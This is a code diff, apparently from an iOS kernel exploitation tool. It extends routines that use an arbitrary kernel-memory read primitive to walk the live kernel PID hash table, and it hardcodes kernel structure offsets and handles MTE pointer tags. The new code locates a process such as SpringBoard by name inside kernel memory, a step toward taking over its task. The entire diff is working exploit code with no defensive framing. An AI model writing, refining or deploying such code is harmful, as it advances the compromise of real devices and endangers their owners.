@@ -123,32 +123,37 @@ static uint32_t RCPIDHash(uint32_t pid)
     return pid;
 }
 
-static BOOL RCResolveProc(const RCDemoLayout *layout, pid_t wanted,
-                          uint64_t *proc, NSString **error)
+static BOOL RCPIDHashTable(const RCDemoLayout *layout,
+                           uint64_t *table, uint32_t *mask,
+                           NSString **error)
 {
     uint64_t descriptor = 0;
-    if (!RCRead(layout->pid_hash_descriptor, &descriptor,
+    if (!layout || !table || !mask ||
+        !RCRead(layout->pid_hash_descriptor, &descriptor,
                 sizeof(descriptor))) {
         return RCFail(error, @"could not read the PID-hash descriptor");
     }
     unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
-    if (shift < 32 || shift > 63) {
-        return RCFail(error, @"PID-hash descriptor has an invalid shift");
-    }
-    uint64_t mask = UINT64_MAX >> shift;
-    if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0) {
-        return RCFail(error, @"PID-hash descriptor has an invalid mask");
-    }
-    // The descriptor stores its bucket-mask shift in bits 55:48. Its low
-    // virtual-address bits identify the table, and a 42-bit kernel keeps the
-    // table's four-bit MTE allocation tag in bits 59:56. Preserve that tag
-    // when the socket primitive later asks the kernel to read the bucket.
-    uint64_t table = RCPointerForAccess(
+    uint64_t candidateMask = shift < 64 ? UINT64_MAX >> shift : 0;
+    uint64_t candidateTable = RCPointerForAccess(
         descriptor, layout->kernel_va_bits);
-    uint64_t index = RCPIDHash((uint32_t)wanted) & (uint32_t)mask;
-    if (!RCKernelPointer(table, layout->kernel_va_bits) || index > mask) {
-        return RCFail(error, @"PID-hash table address is invalid");
+    if (shift < 32 || candidateMask < 7 || candidateMask > UINT16_MAX ||
+        (candidateMask & (candidateMask + 1)) != 0 ||
+        !RCKernelPointer(candidateTable, layout->kernel_va_bits)) {
+        return RCFail(error, @"PID-hash descriptor is invalid");
     }
+    *table = candidateTable;
+    *mask = (uint32_t)candidateMask;
+    return YES;
+}
+
+static BOOL RCResolveProc(const RCDemoLayout *layout, pid_t wanted,
+                          uint64_t *proc, NSString **error)
+{
+    uint64_t table = 0;
+    uint32_t mask = 0;
+    if (!proc || !RCPIDHashTable(layout, &table, &mask, error)) return NO;
+    uint64_t index = RCPIDHash((uint32_t)wanted) & mask;
 
     uint64_t rawLink = 0;
     if (!RCRead(table + index * sizeof(uint64_t), &rawLink,
@@ -175,6 +180,49 @@ static BOOL RCResolveProc(const RCDemoLayout *layout, pid_t wanted,
     }
     return RCFail(error, [NSString stringWithFormat:
         @"PID %d is absent from its kernel hash bucket", wanted]);
+}
+
+static BOOL RCResolveProcName(const RCDemoLayout *layout, const char *wanted,
+                              uint64_t *procOut, pid_t *pidOut,
+                              NSString **error)
+{
+    size_t length = wanted ? strlen(wanted) : 0;
+    uint64_t table = 0;
+    uint32_t mask = 0;
+    if (!length || length >= 32 || !procOut || !pidOut) {
+        return RCFail(error, @"invalid process-name lookup");
+    }
+    if (!RCPIDHashTable(layout, &table, &mask, error)) return NO;
+    for (uint32_t bucket = 0; bucket <= mask; ++bucket) {
+        uint64_t rawLink = 0;
+        if (!RCRead(table + (uint64_t)bucket * sizeof(uint64_t),
+                    &rawLink, sizeof(rawLink))) {
+            return RCFail(error, @"could not read a PID-hash bucket");
+        }
+        for (unsigned chain = 0; chain < 24 && rawLink; ++chain) {
+            uint64_t link = RCPointerForAccess(
+                rawLink, layout->kernel_va_bits);
+            if (!RCKernelPointer(link, layout->kernel_va_bits) ||
+                link < layout->proc_pid_hash_link) break;
+            uint64_t proc = link - layout->proc_pid_hash_link;
+            char name[32] = {0};
+            uint32_t pid = 0;
+            if (!RCRead(proc + layout->proc_name, name, length + 1) ||
+                !RCRead(proc + layout->proc_pid, &pid, sizeof(pid))) {
+                return RCFail(error, @"could not validate a PID-hash entry");
+            }
+            if (pid > 1 && memcmp(name, wanted, length + 1) == 0) {
+                *procOut = proc;
+                *pidOut = (pid_t)pid;
+                return YES;
+            }
+            if (!RCRead(link, &rawLink, sizeof(rawLink))) {
+                return RCFail(error, @"could not follow a PID-hash chain");
+            }
+        }
+    }
+    return RCFail(error, [NSString stringWithFormat:
+        @"process %s is absent from the kernel PID hash", wanted]);
 }
 
 static BOOL RCResolveTask(
@@ -293,6 +341,7 @@ BOOL RCDemoResolveTarget(NSString **error)
     layout.target = layout.kernel_va_bits == 42 ?
         RCDemoTargetDuo : RCDemoTargetLegacy;
     layout.proc_pid = RCProcPIDOffset;
+    layout.proc_name = layout.kernel_va_bits == 42 ? 0x56d : 0x55c;
     layout.proc_ro = RCProcROOffset;
     layout.proc_pid_hash_link = RCProcPIDHashLinkOffset;
     layout.proc_ro_task = RCProcROTaskOffset;
@@ -394,22 +443,15 @@ pid_t RCDemoPIDForName(const char *name)
         }
     }
 
-    // Third-party apps can receive a filtered process list. proc_name still
-    // accepts a caller-supplied PID, so probe the Darwin PID range without a
-    // kernel read. SpringBoard is normally found in the first range.
-    static const pid_t limits[] = {4096, 99999};
-    pid_t first = 2;
-    for (size_t range = 0; range < sizeof(limits) / sizeof(limits[0]);
-         ++range) {
-        for (pid_t pid = first; pid <= limits[range]; ++pid) {
-            char processName[64] = {0};
-            if (proc_name(pid, processName, sizeof(processName)) > 0 &&
-                strcmp(processName, name) == 0) {
-                if (springBoard) gSpringBoardPID = pid;
-                return pid;
-            }
-        }
-        first = limits[range] + 1;
+    // iOS can filter SpringBoard from libproc immediately after a reboot.
+    // The selected profile supplies p_name, and this read-only fallback walks
+    // the same live PID hash already used for PID-to-proc resolution.
+    uint64_t proc = 0;
+    pid_t pid = -1;
+    if (gLayoutReady &&
+        RCResolveProcName(&gLayout, name, &proc, &pid, NULL)) {
+        if (springBoard) gSpringBoardPID = pid;
+        return pid;
     }
     return -1;
 }
